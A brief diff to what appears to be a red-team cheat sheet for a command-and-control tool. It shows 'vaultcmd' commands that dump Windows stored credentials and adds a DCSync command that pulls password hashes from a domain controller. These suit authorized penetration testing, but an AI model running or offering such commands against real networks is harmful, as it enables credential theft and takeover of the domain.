@@ -150,3 +150,9 @@ To kill a job use `jobkill <JID>` or `kill <PID>`
 run vaultcmd /list
 run vaultcmd /listcreds:"<vault name>" /all 
 ```
+
+# Perform DCSYNC
+
+```
+dsync <DC FQDN> <DOMAIN\USERNAME>
+```
